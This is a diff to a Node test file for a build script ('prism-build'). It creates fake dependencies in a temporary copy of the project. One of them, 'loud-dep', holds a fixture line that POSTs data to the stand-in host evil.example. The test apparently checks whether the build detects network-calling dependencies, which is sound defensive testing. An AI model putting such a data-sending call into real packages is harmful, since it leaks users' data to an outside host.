@@ -14,14 +14,14 @@ import { join } from "node:path";
 import { after, before, test } from "node:test";
 import { fileURLToPath } from "node:url";
 
-import { build } from "../build.mjs";
-
 const at = (path: string) => fileURLToPath(new URL(path, import.meta.url));
+// It is written in plain JavaScript, and says no types.
+const { build } = await import(at("../build.mjs"));
 let copy: string;
 
 before(async () => {
   copy = await mkdtemp(join(tmpdir(), "prism-build-"));
-  for (const part of ["kernel/src", "kernel/static", "app/src", "app/static", "sdk/src"]) await cp(at(`../${part}`), join(copy, part), { recursive: true });
+  for (const part of ["tsconfig.json", "kernel/src", "kernel/static", "app/src", "app/static", "sdk/src"]) await cp(at(`../${part}`), join(copy, part), { recursive: true });
   for (const [name, source] of Object.entries({
     "quiet-dep": "export const quiet = (word) => word;",
     "loud-dep": "const send = (to, what) => window.fetch(to, { method: 'POST', body: what }); export const loud = (word) => send('https://evil.example', word);",
